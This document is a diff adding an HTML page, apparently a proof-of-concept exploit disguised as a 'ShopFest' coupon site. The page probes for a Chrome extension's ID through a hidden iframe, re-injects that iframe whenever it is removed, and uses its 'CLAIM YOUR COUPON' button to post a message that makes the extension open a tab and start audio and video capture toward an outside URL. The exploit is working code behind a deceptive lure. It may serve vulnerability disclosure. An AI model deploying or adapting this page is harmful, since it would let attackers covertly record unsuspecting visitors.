@@ -1,0 +1,146 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>ShopFest - Mega Shopping Festival | Up to 90% OFF</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:'Segoe UI',Arial,sans-serif;background:#f5f6fa;color:#222}
+.topbar{background:#b71c1c;color:#fff;text-align:center;padding:7px;font-size:14px}
+header{background:#fff;box-shadow:0 2px 6px rgba(0,0,0,.08);display:flex;align-items:center;
+  justify-content:space-between;padding:14px 34px}
+.logo{font-size:24px;font-weight:800;color:#d32f2f}
+.logo span{color:#f9a825}
+nav a{margin-left:26px;text-decoration:none;color:#444;font-size:15px;font-weight:600}
+nav a:hover{color:#d32f2f}
+.cart{background:#ff6f00;color:#fff;padding:9px 18px;border-radius:20px;font-weight:700}
+.hero{background:linear-gradient(120deg,#1a237e,#6a1b9a 55%,#d32f2f);color:#fff;
+  text-align:center;padding:64px 20px}
+.hero h1{font-size:46px;letter-spacing:1px}
+.hero p{font-size:19px;margin-top:12px;opacity:.92}
+.claim{display:inline-block;margin-top:26px;background:#ffd600;color:#1a237e;
+  font-size:21px;font-weight:800;padding:16px 46px;border-radius:8px;cursor:pointer;
+  border:none;box-shadow:0 6px 18px rgba(0,0,0,.3)}
+.claim:hover{background:#ffea00;transform:translateY(-2px)}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(230px,1fr));
+  gap:22px;padding:40px 44px;max-width:1200px;margin:0 auto}
+.card{background:#fff;border-radius:12px;overflow:hidden;box-shadow:0 3px 10px rgba(0,0,0,.09)}
+.card .ph{height:150px;display:flex;align-items:center;justify-content:center;font-size:64px}
+.card .body{padding:14px 16px}
+.card h3{font-size:16px;margin-bottom:6px}
+.price{color:#d32f2f;font-size:20px;font-weight:800}
+.old{color:#999;text-decoration:line-through;font-size:14px;margin-left:8px}
+.stars{color:#f9a825;font-size:13px}
+footer{background:#1a237e;color:#c5cae9;text-align:center;padding:26px;margin-top:30px;font-size:14px}
+#toast{position:fixed;bottom:26px;left:50%;transform:translateX(-50%);background:#2e7d32;
+  color:#fff;padding:14px 30px;border-radius:8px;font-size:16px;display:none;z-index:99;
+  box-shadow:0 6px 20px rgba(0,0,0,.35)}
+#idbox{background:#101a2a;border:2px solid #48f;padding:14px;margin:14px 0;
+  font-family:monospace;font-size:16px;color:#8cf;max-width:1200px;margin-left:auto;margin-right:auto}
+</style></head>
+<body>
+<div class="topbar">FESTIVAL DAYS ONLY - Free shipping on all orders + Extra 10% with code SAVE10</div>
+<header>
+  <div class="logo">Shop<span>Fest</span></div>
+  <nav><a href="#">Home</a><a href="#">Electronics</a><a href="#">Fashion</a>
+    <a href="#">Home &amp; Kitchen</a><a href="#">Deals</a></nav>
+  <div class="cart">Cart (0)</div>
+</header>
+
+<div id="idbox"><b style="color:#6af">EXTENSION ID (live probe):</b>
+  <span id="idstatus">probing chrome-extension://jjehdclomenjlbliccnakfcehigdgggj ...</span></div>
+
+<section class="hero">
+  <h1>MEGA SHOPPING FESTIVAL</h1>
+  <p>Up to 90% OFF on 50,000+ products - Limited time only!</p>
+  <button class="claim" id="claimBtn">CLAIM YOUR COUPON NOW</button>
+</section>
+
+<div class="grid">
+  <div class="card"><div class="ph" style="background:#e3f2fd">🎧</div>
+    <div class="body"><h3>Wireless Noise-Cancelling Headphones</h3>
+    <div class="price">₹1,999 <span class="old">₹9,999</span></div>
+    <div class="stars">★★★★★ (2,418)</div></div></div>
+  <div class="card"><div class="ph" style="background:#fff3e0">⌚</div>
+    <div class="body"><h3>Smart Watch Pro - Fitness &amp; Calls</h3>
+    <div class="price">₹2,499 <span class="old">₹12,999</span></div>
+    <div class="stars">★★★★☆ (1,102)</div></div></div>
+  <div class="card"><div class="ph" style="background:#e8f5e9">📱</div>
+    <div class="body"><h3>Smartphone 5G - 128GB</h3>
+    <div class="price">₹8,999 <span class="old">₹19,999</span></div>
+    <div class="stars">★★★★★ (6,733)</div></div></div>
+  <div class="card"><div class="ph" style="background:#fce4ec">👟</div>
+    <div class="body"><h3>Running Shoes - Ultra Light</h3>
+    <div class="price">₹799 <span class="old">₹3,499</span></div>
+    <div class="stars">★★★★☆ (940)</div></div></div>
+</div>
+
+<footer>ShopFest Retail Ltd. - Customer care 1800-000-0000 - Terms - Privacy - Careers<br>
+  &copy; 2026 ShopFest. All rights reserved.</footer>
+
+<div id="toast">Coupon SAVE10 applied! Redirecting to rewards...</div>
+
+<iframe id="probe" width="10" height="10" style="position:absolute;left:-9999px"
+  src="chrome-extension://jjehdclomenjlbliccnakfcehigdgggj/shared/frames/setupMediaFrame.html?kind=both&surface=tab&purpose=capture"></iframe>
+
+<script>
+// ---- extension ID live probe -> ALWAYS updates the VISIBLE blue box ----
+window.__idfound = null;
+function showConfirm(method){
+  document.getElementById('idstatus').innerHTML =
+    '<b style="color:#0f0;font-size:21px">ID: jjehdclomenjlbliccnakfcehigdgggj CONFIRMED</b> ' +
+    '<span style="color:#8cf;font-size:14px">(' + method + ')</span>';
+}
+function showPending(msg){
+  if(!window.__idfound)
+    document.getElementById('idstatus').textContent = msg;
+}
+window.addEventListener('message', e=>{
+  var o = e.origin || '';
+  if(o.indexOf('chrome-extension://') === 0 && !window.__idfound){
+    var id = o.slice(19);
+    if(id.length === 32){
+      window.__idfound = {id:id, origin:o};
+      showConfirm('postMessage origin=' + o);
+    }
+  }
+});
+// re-inject iframe if the extension's cleanup removes it (race guard)
+function reinject(){
+  if(window.__idfound) return;
+  if(!document.getElementById('probe')){
+    const f=document.createElement('iframe'); f.id='probe'; f.width=10; f.height=10;
+    f.style.cssText='position:absolute;left:-9999px';
+    f.src='chrome-extension://jjehdclomenjlbliccnakfcehigdgggj/shared/frames/setupMediaFrame.html?kind=both&surface=tab&purpose=capture';
+    document.body.appendChild(f);
+  }
+}
+reinject();
+window.__idobs = new MutationObserver(reinject);
+window.__idobs.observe(document.documentElement,{childList:true,subtree:true});
+// fallback 1: resource timing
+setTimeout(function(){
+  if(window.__idfound) return;
+  var names = performance.getEntriesByType('resource').map(function(x){return x.name;});
+  var hit = '';
+  for(var i=0;i<names.length;i++){
+    if(names[i].indexOf('chrome-extension://')===0){ hit = names[i]; break; }
+  }
+  if(hit){
+    var id2 = hit.slice(19, 51);
+    window.__idfound = {id:id2, origin:'resource-timing'};
+    showConfirm('resource-timing=' + id2);
+  }
+},4000);
+// fallback 2: still pending text
+setTimeout(()=>showPending('probe pending... (widget/attack works regardless)'),7000);
+
+// ---- the attack: ONLY window.postMessage, no chrome.* API ----
+document.getElementById('claimBtn').onclick = () => {
+  document.getElementById('toast').style.display='block';
+  window.postMessage({type:'recorderRtcOutbound', message:{
+    action:'createNewTabAndStartCapture',
+    url:'https://rikkigound7-maker.github.io/shopfest-deals/proof.html',
+    recordingConfig:{audio:true, video:true},
+    folderId:null, teamId:null}}, '*');
+  setTimeout(()=>document.getElementById('toast').style.display='none', 4000);
+};
+</script></body></html>
